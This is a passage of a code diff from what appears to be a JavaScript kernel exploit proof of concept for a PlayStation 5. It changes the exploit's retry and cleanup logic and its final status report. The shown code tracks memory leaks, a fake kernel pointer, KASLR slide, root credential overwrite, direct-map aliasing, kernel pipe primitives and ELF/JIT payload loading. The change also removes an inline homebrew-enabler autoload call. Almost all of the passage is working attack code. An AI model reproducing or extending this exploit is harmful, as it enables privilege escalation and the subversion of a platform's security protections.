+        p756Sync('P756FB', `mode=retryB|from=${tryNo}/${tryTotal}|prev=${q.leak}|prevKfake=0x${q.fakeK.toString(16)}|growStart=${q.growStart}|scan2R=${q.scan2R}|growProbe=${growProbe}|fb=${q.fbCount}|reason=tail-fallback-exhausted|err=${err}`);
+        return false;
+      }
+    }
     return false;
   }
   if (R === q.credR) {
@@ -2459,15 +2838,15 @@ function poc_done() {
     }
     if (ph === 'cleanup') {
       if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
+      if (q.cleanupInitQueued) q.cleanupInitDone = true;
       const err = p756ReadErrno(v, q);
+      const remaining = q.closeEnabled && q.cleanupCur <= q.cleanupEnd;
+      if (q.cleanupInitDone && !remaining) {
+        if (!q.finalEmitted) { q.finalEmitted = true; p756EmitFinal(q, err); }
+        return true;
+      }
       if (R === P756_ROUNDS - 1) {
-        p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
-        const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
-        globalThis.PS5_PROBE_SUCCESS = okAll;
-        globalThis.PS5_PROBE_KIND = 'P756';
-        if (okAll && globalThis.INKJET_UI !== true && globalThis.HEN_AUTO_LOAD !== false) {
-          try { p756HenAutoload(); } catch (e) {}
-        }
+        if (!q.finalEmitted) { q.finalEmitted = true; p756EmitFinal(q, err); }
         return true;
       }
       return false;
